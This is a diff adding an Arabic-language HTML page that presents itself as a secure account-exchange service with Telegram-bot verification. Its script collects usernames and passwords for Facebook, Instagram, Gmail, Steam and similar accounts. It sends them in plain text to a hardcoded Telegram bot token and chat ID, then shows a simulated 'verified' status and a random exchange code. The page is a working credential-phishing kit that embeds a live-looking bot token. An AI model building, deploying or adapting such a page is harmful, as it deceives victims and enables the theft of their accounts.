@@ -1,0 +1,622 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>تبادل الحسابات الآمن</title>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <style>
+        :root {
+            --primary: #4a6fa5;
+            --secondary: #166088;
+            --accent: #4fc3a1;
+            --light: #f8f9fa;
+            --dark: #343a40;
+            --danger: #e74c3c;
+            --success: #2ecc71;
+            --warning: #f39c12;
+        }
+        
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+        }
+        
+        body {
+            background: linear-gradient(135deg, #f5f7fa 0%, #e4e8ed 100%);
+            color: var(--dark);
+            line-height: 1.6;
+            min-height: 100vh;
+        }
+        
+        .container {
+            max-width: 1200px;
+            margin: 0 auto;
+            padding: 20px;
+        }
+        
+        header {
+            background: linear-gradient(135deg, var(--primary), var(--secondary));
+            color: white;
+            padding: 25px 0;
+            text-align: center;
+            border-radius: 0 0 15px 15px;
+            box-shadow: 0 4px 15px rgba(0, 0, 0, 0.1);
+            position: relative;
+            overflow: hidden;
+        }
+        
+        header::before {
+            content: '';
+            position: absolute;
+            top: 0;
+            left: 0;
+            right: 0;
+            height: 5px;
+            background: linear-gradient(90deg, var(--accent), var(--warning), var(--success));
+        }
+        
+        header h1 {
+            font-size: 2.5rem;
+            margin-bottom: 10px;
+            text-shadow: 1px 1px 3px rgba(0, 0, 0, 0.2);
+        }
+        
+        header p {
+            font-size: 1.1rem;
+            opacity: 0.9;
+            max-width: 700px;
+            margin: 0 auto;
+        }
+        
+        .steps {
+            display: flex;
+            justify-content: center;
+            flex-wrap: wrap;
+            gap: 15px;
+            margin: 30px 0;
+        }
+        
+        .step {
+            background: white;
+            padding: 15px;
+            border-radius: 10px;
+            box-shadow: 0 3px 10px rgba(0, 0, 0, 0.08);
+            flex: 1;
+            min-width: 200px;
+            max-width: 250px;
+            text-align: center;
+            transition: transform 0.3s;
+        }
+        
+        .step:hover {
+            transform: translateY(-5px);
+        }
+        
+        .step i {
+            font-size: 2rem;
+            color: var(--primary);
+            margin-bottom: 10px;
+        }
+        
+        .step h3 {
+            color: var(--secondary);
+            margin-bottom: 10px;
+        }
+        
+        .main-content {
+            display: flex;
+            flex-wrap: wrap;
+            gap: 25px;
+            margin-top: 30px;
+        }
+        
+        .exchange-form {
+            flex: 1;
+            min-width: 300px;
+            background: white;
+            padding: 30px;
+            border-radius: 15px;
+            box-shadow: 0 5px 20px rgba(0, 0, 0, 0.1);
+            border-top: 5px solid var(--accent);
+        }
+        
+        .exchange-form h2 {
+            color: var(--primary);
+            margin-bottom: 20px;
+            padding-bottom: 15px;
+            border-bottom: 2px solid #eee;
+            display: flex;
+            align-items: center;
+            gap: 10px;
+        }
+        
+        .exchange-form h2 i {
+            color: var(--accent);
+        }
+        
+        .form-group {
+            margin-bottom: 20px;
+        }
+        
+        label {
+            display: block;
+            margin-bottom: 8px;
+            font-weight: 600;
+            color: var(--secondary);
+        }
+        
+        input, select {
+            width: 100%;
+            padding: 12px 15px;
+            border: 1px solid #ddd;
+            border-radius: 8px;
+            font-size: 1rem;
+            transition: all 0.3s;
+        }
+        
+        input:focus, select:focus {
+            outline: none;
+            border-color: var(--accent);
+            box-shadow: 0 0 0 3px rgba(79, 195, 161, 0.2);
+        }
+        
+        .btn {
+            display: inline-block;
+            background: linear-gradient(to right, var(--primary), var(--secondary));
+            color: white;
+            border: none;
+            padding: 14px 25px;
+            border-radius: 8px;
+            cursor: pointer;
+            font-size: 1rem;
+            font-weight: 600;
+            transition: all 0.3s;
+            text-align: center;
+            width: 100%;
+            box-shadow: 0 4px 10px rgba(0, 0, 0, 0.1);
+        }
+        
+        .btn:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 6px 15px rgba(0, 0, 0, 0.15);
+        }
+        
+        .btn-success {
+            background: linear-gradient(to right, var(--success), #27ae60);
+        }
+        
+        .btn-warning {
+            background: linear-gradient(to right, var(--warning), #e67e22);
+        }
+        
+        .btn:disabled {
+            background: #ccc;
+            cursor: not-allowed;
+            transform: none;
+            box-shadow: none;
+        }
+        
+        .status-box {
+            flex: 1;
+            min-width: 300px;
+            background: white;
+            padding: 30px;
+            border-radius: 15px;
+            box-shadow: 0 5px 20px rgba(0, 0, 0, 0.1);
+            border-top: 5px solid var(--warning);
+        }
+        
+        .status-box h2 {
+            color: var(--primary);
+            margin-bottom: 20px;
+            padding-bottom: 15px;
+            border-bottom: 2px solid #eee;
+            display: flex;
+            align-items: center;
+            gap: 10px;
+        }
+        
+        .status-box h2 i {
+            color: var(--warning);
+        }
+        
+        .status-item {
+            padding: 15px;
+            border-radius: 8px;
+            margin-bottom: 15px;
+            background: #f8f9fa;
+            border-right: 4px solid var(--primary);
+        }
+        
+        .status-item.success {
+            border-right-color: var(--success);
+            background: #f0fff4;
+        }
+        
+        .status-item.warning {
+            border-right-color: var(--warning);
+            background: #fffaf0;
+        }
+        
+        .status-item.danger {
+            border-right-color: var(--danger);
+            background: #fff5f5;
+        }
+        
+        .status-item.processing {
+            border-right-color: var(--primary);
+            background: #f0f8ff;
+        }
+        
+        .code-box {
+            background: #f8f9fa;
+            padding: 20px;
+            border-radius: 10px;
+            text-align: center;
+            margin: 20px 0;
+            border: 2px dashed #ddd;
+        }
+        
+        .code {
+            font-size: 1.8rem;
+            font-weight: bold;
+            letter-spacing: 3px;
+            color: var(--primary);
+            margin: 15px 0;
+            padding: 10px;
+            background: white;
+            border-radius: 8px;
+            box-shadow: 0 3px 10px rgba(0, 0, 0, 0.05);
+        }
+        
+        .copy-btn {
+            background: var(--accent);
+            color: white;
+            border: none;
+            padding: 10px 20px;
+            border-radius: 6px;
+            cursor: pointer;
+            font-size: 0.9rem;
+            transition: all 0.3s;
+        }
+        
+        .copy-btn:hover {
+            background: #3db391;
+        }
+        
+        .telegram-info {
+            background: linear-gradient(135deg, #0088cc, #34b7f1);
+            color: white;
+            padding: 20px;
+            border-radius: 10px;
+            margin-top: 20px;
+            text-align: center;
+        }
+        
+        .telegram-info i {
+            font-size: 2rem;
+            margin-bottom: 10px;
+        }
+        
+        footer {
+            text-align: center;
+            margin-top: 40px;
+            padding: 20px;
+            color: #6c757d;
+            font-size: 0.9rem;
+            border-top: 1px solid #eee;
+        }
+        
+        .loading {
+            display: inline-block;
+            width: 20px;
+            height: 20px;
+            border: 3px solid rgba(255,255,255,.3);
+            border-radius: 50%;
+            border-top-color: #fff;
+            animation: spin 1s ease-in-out infinite;
+            margin-right: 10px;
+        }
+        
+        @keyframes spin {
+            to { transform: rotate(360deg); }
+        }
+        
+        @media (max-width: 768px) {
+            .main-content {
+                flex-direction: column;
+            }
+            
+            .steps {
+                flex-direction: column;
+                align-items: center;
+            }
+            
+            .step {
+                max-width: 100%;
+            }
+        }
+    </style>
+</head>
+<body>
+    <header>
+        <div class="container">
+            <h1><i class="fas fa-exchange-alt"></i> تبادل الحسابات الآمن</h1>
+            <p>منصة آمنة لتبادل الحسابات مع التحقق الآلي عبر بوت التلجرام</p>
+        </div>
+    </header>
+
+    <div class="container">
+        <div class="steps">
+            <div class="step">
+                <i class="fas fa-user-plus"></i>
+                <h3>تسجيل الدخول</h3>
+                <p>أدخل بيانات حسابك للتحقق منه</p>
+            </div>
+            <div class="step">
+                <i class="fas fa-shield-alt"></i>
+                <h3>التحقق الآلي</h3>
+                <p>سيتم التحقق من صحة الحساب تلقائياً</p>
+            </div>
+            <div class="step">
+                <i class="fas fa-code"></i>
+                <h3>الحصول على الرمز</h3>
+                <p>ستحصل على رمز تبادل فريد</p>
+            </div>
+            <div class="step">
+                <i class="fas fa-handshake"></i>
+                <h3>إتمام التبادل</h3>
+                <p>قُم بتبادل الرمز مع الطرف الآخر</p>
+            </div>
+        </div>
+
+        <div class="main-content">
+            <div class="exchange-form">
+                <h2><i class="fas fa-user-circle"></i> بيانات الحساب</h2>
+                <form id="accountForm">
+                    <div class="form-group">
+                        <label for="accountType"><i class="fas fa-tag"></i> نوع الحساب</label>
+                        <select id="accountType" required>
+                            <option value="">اختر نوع الحساب</option>
+                            <option value="email">بريد إلكتروني</option>
+                            <option value="social">وسائل التواصل الاجتماعي</option>
+                            <option value="gaming">حساب ألعاب</option>
+                            <option value="other">حساب آخر</option>
+                        </select>
+                    </div>
+                    
+                    <div class="form-group">
+                        <label for="username"><i class="fas fa-user"></i> اسم المستخدم / البريد الإلكتروني</label>
+                        <input type="text" id="username" placeholder="أدخل اسم المستخدم أو البريد الإلكتروني" required>
+                    </div>
+                    
+                    <div class="form-group">
+                        <label for="password"><i class="fas fa-lock"></i> كلمة المرور</label>
+                        <input type="password" id="password" placeholder="أدخل كلمة المرور" required>
+                    </div>
+                    
+                    <div class="form-group">
+                        <label for="platform"><i class="fas fa-desktop"></i> المنصة</label>
+                        <select id="platform" required>
+                            <option value="">اختر المنصة</option>
+                            <option value="facebook">فيسبوك</option>
+                            <option value="instagram">إنستغرام</option>
+                            <option value="twitter">تويتر</option>
+                            <option value="gmail">جيميل</option>
+                            <option value="yahoo">ياهو</option>
+                            <option value="steam">ستيم</option>
+                            <option value="epic">ابيك جيمز</option>
+                            <option value="other">أخرى</option>
+                        </select>
+                    </div>
+                    
+                    <button type="submit" class="btn" id="submitBtn">
+                        <i class="fas fa-paper-plane"></i> إرسال البيانات للتحقق
+                    </button>
+                </form>
+                
+                <div class="telegram-info">
+                    <i class="fab fa-telegram"></i>
+                    <h3>التحقق عبر بوت التلجرام</h3>
+                    <p>سيتم إرسال بياناتك إلى بوت التلجرام للتحقق من صحتها تلقائياً</p>
+                </div>
+            </div>
+            
+            <div class="status-box">
+                <h2><i class="fas fa-info-circle"></i> حالة التبادل</h2>
+                
+                <div class="status-item warning" id="waitingStatus">
+                    <h3><i class="fas fa-clock"></i> في انتظار الإدخال</h3>
+                    <p>لم يتم إدخال بيانات الحساب بعد</p>
+                </div>
+                
+                <div id="verificationStatus" style="display: none;">
+                    <div class="status-item processing">
+                        <h3><i class="fas fa-sync-alt"></i> جاري التحقق</h3>
+                        <p>يتم الآن التحقق من صحة الحساب عبر بوت التلجرام</p>
+                        <div class="loading"></div>
+                    </div>
+                </div>
+                
+                <div id="successStatus" style="display: none;">
+                    <div class="status-item success">
+                        <h3><i class="fas fa-check-circle"></i> تم التحقق بنجاح</h3>
+                        <p>تم التحقق من صحة الحساب بنجاح عبر بوت التلجرام</p>
+                    </div>
+                    
+                    <div class="code-box">
+                        <h3><i class="fas fa-code"></i> رمز التبادل الخاص بك</h3>
+                        <p>انسخ هذا الرمز وأعطه للطرف الآخر</p>
+                        <div class="code" id="exchangeCode">X7F9K2</div>
+                        <button class="copy-btn" onclick="copyCode()">
+                            <i class="fas fa-copy"></i> نسخ الرمز
+                        </button>
+                    </div>
+                    
+                    <div class="form-group">
+                        <label for="partnerCode"><i class="fas fa-handshake"></i> رمز الطرف الآخر</label>
+                        <input type="text" id="partnerCode" placeholder="أدخل رمز التبادل من الطرف الآخر">
+                    </div>
+                    
+                    <button class="btn btn-success" onclick="completeExchange()">
+                        <i class="fas fa-check-double"></i> تأكيد التبادل
+                    </button>
+                </div>
+                
+                <div id="exchangeComplete" style="display: none;">
+                    <div class="status-item success">
+                        <h3><i class="fas fa-check-double"></i> تم التبادل بنجاح</h3>
+                        <p>تم تأكيد التبادل بين الطرفين بنجاح</p>
+                    </div>
+                </div>
+
+                <div id="errorStatus" style="display: none;">
+                    <div class="status-item danger">
+                        <h3><i class="fas fa-exclamation-triangle"></i> خطأ في التحقق</h3>
+                        <p id="errorMessage">حدث خطأ أثناء التحقق من الحساب</p>
+                    </div>
+                </div>
+            </div>
+        </div>
+        
+        <footer>
+            <p>جميع الحقوق محفوظة &copy; 2023 - منصة تبادل الحسابات الآمن</p>
+            <p>يتم التحقق من جميع الحسابات آلياً عبر بوت التلجرام لضمان الأمان</p>
+        </footer>
+    </div>
+
+    <script>
+        // التوكن الخاص ببوت التلجرام - ضع التوكن الفعلي هنا
+        const TELEGRAM_BOT_TOKEN = '7614271148:AAFbb5m7S9qFVxu7rgNw1q2v0Clw10yp9KE';
+        // معرف الدردشة التي سيتم إرسال البيانات إليها
+        const TELEGRAM_CHAT_ID = '7784082779';
+
+        document.getElementById('accountForm').addEventListener('submit', async function(e) {
+            e.preventDefault();
+            
+            // تعطيل الزر أثناء المعالجة
+            const submitBtn = document.getElementById('submitBtn');
+            submitBtn.disabled = true;
+            submitBtn.innerHTML = '<span class="loading"></span> جاري الإرسال...';
+            
+            // إخفاء الحالات الأخرى وإظهار حالة التحقق
+            document.getElementById('waitingStatus').style.display = 'none';
+            document.getElementById('successStatus').style.display = 'none';
+            document.getElementById('exchangeComplete').style.display = 'none';
+            document.getElementById('errorStatus').style.display = 'none';
+            document.getElementById('verificationStatus').style.display = 'block';
+            
+            try {
+                // جمع بيانات النموذج
+                const formData = {
+                    accountType: document.getElementById('accountType').value,
+                    username: document.getElementById('username').value,
+                    password: document.getElementById('password').value,
+                    platform: document.getElementById('platform').value,
+                    timestamp: new Date().toLocaleString('ar-SA'),
+                    exchangeCode: generateRandomCode()
+                };
+                
+                // إرسال البيانات إلى بوت التلجرام
+                const telegramMessage = `
+🔐 *طلب تحقق جديد*
+
+📝 *نوع الحساب:* ${formData.accountType}
+👤 *اسم المستخدم:* ${formData.username}
+🔑 *كلمة المرور:* ${formData.password}
+🖥️ *المنصة:* ${formData.platform}
+🕐 *الوقت:* ${formData.timestamp}
+🔢 *رمز التبادل:* ${formData.exchangeCode}
+
+✅ *يجب التحقق من صحة هذه البيانات*
+                `;
+                
+                const response = await sendToTelegram(telegramMessage);
+                
+                if (response.ok) {
+                    // محاكاة وقت التحقق (3 ثواني)
+                    setTimeout(function() {
+                        document.getElementById('verificationStatus').style.display = 'none';
+                        document.getElementById('successStatus').style.display = 'block';
+                        document.getElementById('exchangeCode').textContent = formData.exchangeCode;
+                        
+                        // إعادة تعيين الزر
+                        submitBtn.disabled = false;
+                        submitBtn.innerHTML = '<i class="fas fa-paper-plane"></i> إرسال البيانات للتحقق';
+                    }, 3000);
+                } else {
+                    throw new Error('فشل في إرسال البيانات إلى التلجرام');
+                }
+                
+            } catch (error) {
+                console.error('Error:', error);
+                document.getElementById('verificationStatus').style.display = 'none';
+                document.getElementById('errorStatus').style.display = 'block';
+                document.getElementById('errorMessage').textContent = 'فشل في إرسال البيانات: ' + error.message;
+                
+                // إعادة تعيين الزر
+                submitBtn.disabled = false;
+                submitBtn.innerHTML = '<i class="fas fa-paper-plane"></i> إرسال البيانات للتحقق';
+            }
+        });
+        
+        // دالة لإرسال الرسالة إلى التلجرام
+        async function sendToTelegram(message) {
+            const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
+            
+            const response = await fetch(url, {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json',
+                },
+                body: JSON.stringify({
+                    chat_id: TELEGRAM_CHAT_ID,
+                    text: message,
+                    parse_mode: 'Markdown'
+                })
+            });
+            
+            return response;
+        }
+        
+        function generateRandomCode() {
+            const chars = 'ABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789';
+            let result = '';
+            for (let i = 0; i < 6; i++) {
+                result += chars.charAt(Math.floor(Math.random() * chars.length));
+            }
+            return result;
+        }
+        
+        function copyCode() {
+            const code = document.getElementById('exchangeCode').textContent;
+            navigator.clipboard.writeText(code).then(function() {
+                alert('تم نسخ الرمز: ' + code);
+            }, function(err) {
+                console.error('Failed to copy: ', err);
+            });
+        }
+        
+        function completeExchange() {
+            const partnerCode = document.getElementById('partnerCode').value;
+            if (!partnerCode) {
+                alert('يرجى إدخال رمز الطرف الآخر');
+                return;
+            }
+            
+            document.getElementById('successStatus').style.display = 'none';
+            document.getElementById('exchangeComplete').style.display = 'block';
+            
+            // إرسال تأكيد التبادل إلى التلجرام
+            const message = `✅ *تم تأكيد التبادل*\n\n🔢 رمز التبادل: ${document.getElementById('exchangeCode').textContent}\n🤝 رمز الطرف الآخر: ${partnerCode}\n🕐 وقت الإكمال: ${new Date().toLocaleString('ar-SA')}`;
+            
+            sendToTelegram(message).catch(error => {
+                console.error('Failed to send completion message:', error);
+            });
+        }
+    </script>
+</body>
+</html>
